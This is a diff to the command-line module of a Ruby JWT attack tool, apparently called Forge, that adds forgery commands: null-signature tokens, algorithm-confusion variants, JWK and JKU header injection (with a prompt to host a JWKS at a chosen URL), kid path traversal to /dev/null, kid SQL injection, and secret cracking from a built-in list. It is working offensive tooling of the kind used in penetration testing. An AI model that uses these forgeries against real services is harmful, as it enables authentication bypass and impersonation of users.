@@ -9,6 +9,8 @@ require_relative "report"
 
 module Forge
   module CLI
+    COMMANDS = %w[analyze decode none nullsig confusion jwk jku kid crack tamper sign].freeze
+
     module_function
 
     def run(argv)
@@ -18,15 +20,18 @@ module Forge
         return 0
       end
 
-      commands = %w[analyze decode none confusion crack tamper sign]
-      command = commands.include?(positional.first) ? positional.shift : "analyze"
+      command = COMMANDS.include?(positional.first) ? positional.shift : "analyze"
       color = $stdout.tty? && !options[:nocolor]
       warn Banner.render($stderr.tty? && !options[:nocolor]) unless options[:quiet]
 
       case command
       when "analyze", "decode" then analyze(positional, options, color)
       when "none" then none(positional, options)
+      when "nullsig" then nullsig(positional)
       when "confusion" then confusion(positional, options)
+      when "jwk" then jwk(positional, options)
+      when "jku" then jku(positional, options)
+      when "kid" then kid(positional, options)
       when "crack" then crack(positional, options, color)
       when "tamper" then tamper(positional, options)
       when "sign" then sign(options)
@@ -57,8 +62,14 @@ module Forge
       if options[:json]
         Report.json(variants, $stdout)
       else
-        variants.each { |variant| puts "#{variant["alg"]}\t#{variant["token"]}" }
+        variants.each { |variant| puts "#{variant["alg"]}/#{variant["variant"]}\t#{variant["token"]}" }
       end
+      0
+    end
+
+    def nullsig(positional)
+      token = Token.parse(require_token(positional))
+      puts Attack.null_signature(token)
       0
     end
 
@@ -67,20 +78,59 @@ module Forge
       raise ArgumentError, "confusion needs -pub <public-key.pem>" unless options[:public]
 
       pem = File.read(options[:public])
-      puts Attack.confusion(token, pem)
+      algorithm = options[:algorithm] || "HS256"
+      variants = Attack.confusion_variants(token, pem, algorithm)
+      if options[:json]
+        Report.json(variants, $stdout)
+      else
+        variants.each { |variant| puts "#{variant["form"]}\t#{variant["token"]}" }
+      end
+      0
+    end
+
+    def jwk(positional, options)
+      token = Token.parse(require_token(positional))
+      result = Attack.jwk_injection(token, payload(token, options))
+      emit_forgery(result, options)
+      0
+    end
+
+    def jku(positional, options)
+      token = Token.parse(require_token(positional))
+      raise ArgumentError, "jku needs -jku <url>" unless options[:jku]
+
+      result = Attack.jku_injection(token, options[:jku], payload(token, options))
+      if options[:json]
+        Report.json(result, $stdout)
+      else
+        puts result["token"]
+        warn "host this JWKS at #{options[:jku]}:"
+        warn result["jwks"]
+      end
+      0
+    end
+
+    def kid(positional, options)
+      token = Token.parse(require_token(positional))
+      forged =
+        if options[:sqli]
+          Attack.kid_injection(token, options[:sqli], options[:secret] || "", payload(token, options))
+        else
+          Attack.kid_file(token, options[:file] || "../../../../../../dev/null", options[:secret] || "", payload(token, options))
+        end
+      puts forged
       0
     end
 
     def crack(positional, options, color)
       token = Token.parse(require_token(positional))
-      raise ArgumentError, "crack needs -w <wordlist>" unless options[:wordlist]
-
-      secret = Crack.run(token, Crack.from_file(options[:wordlist]))
+      candidates = options[:wordlist] ? Crack.from_file(options[:wordlist]) : Crack.common
+      secret = Crack.run(token, candidates)
       if secret
         Report.emit(options[:json] ? JSON.generate("secret" => secret) : "#{Report.tag("critical", "CRACKED", color)} secret is #{secret.inspect}", $stdout)
         0
       else
-        Report.emit("secret not found in the wordlist", $stdout)
+        Report.emit("secret not found", $stdout)
         1
       end
     end
@@ -99,6 +149,19 @@ module Forge
       algorithm = options[:algorithm] || "HS256"
       puts Attack.sign(options[:set], options[:secret], algorithm)
       0
+    end
+
+    def payload(token, options)
+      base = token.payload.is_a?(Hash) ? token.payload : {}
+      base.merge(options[:set])
+    end
+
+    def emit_forgery(result, options)
+      if options[:json]
+        Report.json(result, $stdout)
+      else
+        puts result["token"]
+      end
     end
 
     def require_token(positional)
@@ -124,6 +187,9 @@ module Forge
         when "-pub", "-public" then index += 1; options[:public] = argv[index]
         when "-secret" then index += 1; options[:secret] = argv[index]
         when "-alg" then index += 1; options[:algorithm] = argv[index]
+        when "-jku" then index += 1; options[:jku] = argv[index]
+        when "-file" then index += 1; options[:file] = argv[index]
+        when "-sqli" then index += 1; options[:sqli] = argv[index]
         when "-set", "-claim"
           index += 1
           key, value = split_pair(argv[index])
